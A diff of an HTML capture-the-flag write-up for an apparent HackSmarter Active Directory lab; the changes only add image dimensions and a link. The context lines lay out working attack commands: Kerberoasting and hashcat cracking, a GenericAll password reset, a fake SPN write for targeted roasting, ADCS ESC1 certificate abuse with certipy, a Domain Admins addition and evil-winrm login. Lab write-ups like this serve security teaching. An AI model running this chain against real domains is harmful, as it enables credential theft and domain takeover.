@@ -74,16 +74,16 @@
 hashcat -m 13100 kerberoast.txt rockyou.txt      # cracked from rockyou</code></pre></div>
 <p><code>alt.svc</code> has no group memberships and no extra share access, so on its own it is only a pivot. I ran a full BloodHound collection with it (<code>nxc ldap --bloodhound --collection ALL</code>), which also pulled 34 certificate templates and 1 enterprise CA.</p>
 </div></div><div class="hop" id="h4" data-hop="4"><div class="side"><div class="n">04</div><div class="via">ACL abuse</div></div><div><h3>ACL abuse: alt.svc → Yorinobu</h3>
-<figure><img alt="BloodHound graph showing alt.svc with GenericAll over Yorinobu" loading="lazy" src="img/01-bloodhound-altsvc-genericall.png"/><figcaption>Fig. 1 · alt.svc → GenericAll → Yorinobu</figcaption></figure>
+<figure><img width="1513" height="759" alt="BloodHound graph showing alt.svc with GenericAll over Yorinobu" loading="lazy" src="img/01-bloodhound-altsvc-genericall.png"/><figcaption>Fig. 1 · alt.svc → GenericAll → Yorinobu</figcaption></figure>
 <p>The graph shows the way forward: <strong><code>alt.svc</code> holds GenericAll over <code>Yorinobu</code></strong>, so I can reset that user's password without knowing the old one.</p>
 <div class="term"><div class="bar"><span>acl abuse</span><button class="cp">copy</button></div><pre><code>nxc smb &lt;target&gt; -u alt.svc -p '&lt;pw&gt;' -M change-password -o USER='Yorinobu' NEWPASS='Password123!'</code></pre></div>
 </div></div><div class="hop" id="h5" data-hop="5"><div class="side"><div class="n">05</div><div class="via">Targeted Kerberoasting</div></div><div><h3>Targeted Kerberoasting: Yorinobu → Soulkiller.svc</h3>
-<figure><img alt="BloodHound graph showing Yorinobu with GenericWrite over Soulkiller.svc" loading="lazy" src="img/02-bloodhound-yorinobu-genericwrite.png"/><figcaption>Fig. 2 · Yorinobu → GenericWrite → Soulkiller.svc</figcaption></figure>
+<figure><img width="1352" height="704" alt="BloodHound graph showing Yorinobu with GenericWrite over Soulkiller.svc" loading="lazy" src="img/02-bloodhound-yorinobu-genericwrite.png"/><figcaption>Fig. 2 · Yorinobu → GenericWrite → Soulkiller.svc</figcaption></figure>
 <h4>Known</h4><div>Yorinobu has <strong>GenericWrite</strong> over <code>Soulkiller.svc</code>, the account described as certificate management. It was not roastable because it had no SPN.</div><h4>Hypothesis</h4><div>GenericWrite includes the right to write <code>servicePrincipalName</code>. Giving the account an SPN makes it roastable on demand.</div><h4>Action</h4><div><div class="term"><div class="bar"><span>targeted kerberoasting</span><button class="cp">copy</button></div><pre><code>bloodyad -d hacksmarter.local -u Yorinobu -p 'Password123!' --host &lt;target&gt; set object 'Soulkiller.svc' servicePrincipalName -v 'fake/SPN'
 nxc ldap &lt;target&gt; -u Yorinobu -p 'Password123!' --kerberoasting soulkiller.txt
 hashcat -m 13100 soulkiller.txt rockyou.txt</code></pre></div></div><div class="why"><b>Result</b>The ticket cracked from <code>rockyou</code>, giving <code>Soulkiller.svc</code> credentials.</div>
 </div></div><div class="hop" id="h6" data-hop="6"><div class="side"><div class="n">06</div><div class="via">ADCS ESC1</div></div><div><h3>ADCS ESC1: Soulkiller.svc → Administrator</h3>
-<figure><img alt="BloodHound graph showing Soulkiller.svc with Enroll rights on the AI_TAKEOVER template" loading="lazy" src="img/03-bloodhound-soulkiller-enroll.png"/><figcaption>Fig. 3 · Soulkiller.svc can enroll in AI_TAKEOVER</figcaption></figure>
+<figure><img width="1300" height="649" alt="BloodHound graph showing Soulkiller.svc with Enroll rights on the AI_TAKEOVER template" loading="lazy" src="img/03-bloodhound-soulkiller-enroll.png"/><figcaption>Fig. 3 · Soulkiller.svc can enroll in AI_TAKEOVER</figcaption></figure>
 <p><code>certipy find</code> flagged a custom template. Only <code>Soulkiller.svc</code> can enroll in it, which is why I needed that account before the certificate path was usable.</p>
 <div class="tbl"><table>
 <thead><tr><th>Template</th><th>Client auth</th><th>Enrollee supplies subject</th><th>Manager approval</th><th>Signatures</th><th>Enroll</th></tr></thead>
@@ -100,7 +100,7 @@ certipy auth -pfx administrator.pfx -dc-ip &lt;target&gt;</code></pre></div>
 # add_user_to_group alt.svc "Domain Admins"
 evil-winrm -i &lt;target&gt; -u alt.svc -p '&lt;pw&gt;'</code></pre></div>
 <p>Running as Administrator inside the LDAP shell, I added <code>alt.svc</code> to <code>Domain Admins</code> and logged on over WinRM with that account, then read <code>root.txt</code> from the Administrator desktop.</p>
-<figure><img alt="Terminal showing root.txt downloaded from the Administrator desktop, flag redacted" loading="lazy" src="img/04-administrator-root-flag-redacted.png"/><figcaption>Fig. 4 · root.txt retrieved (flag redacted)</figcaption></figure>
+<figure><img width="674" height="237" alt="Terminal showing root.txt downloaded from the Administrator desktop, flag redacted" loading="lazy" src="img/04-administrator-root-flag-redacted.png"/><figcaption>Fig. 4 · root.txt retrieved (flag redacted)</figcaption></figure>
 </div></div></section>
 <section id="attack"><span class="eyebrow">Mapping</span><h2>MITRE ATT&amp;CK mapping</h2>
 
@@ -146,6 +146,7 @@ evil-winrm -i &lt;target&gt; -u alt.svc -p '&lt;pw&gt;'</code></pre></div>
 <section id="more"><span class="eyebrow">Keep reading</span><h2>More case files</h2>
 
 <ul>
+<li><a href="/writeups/shadowgate/">HackSmarter: ShadowGate</a></li>
 <li><a href="/writeups/kitsune/">HackSmarter: Kitsune</a></li>
 <li><a href="/writeups/martiniad/">HackSmarter: MartiniAD</a></li>
 <li><a href="/writeups/gitoops/">HackSmarter: GitOops</a></li>
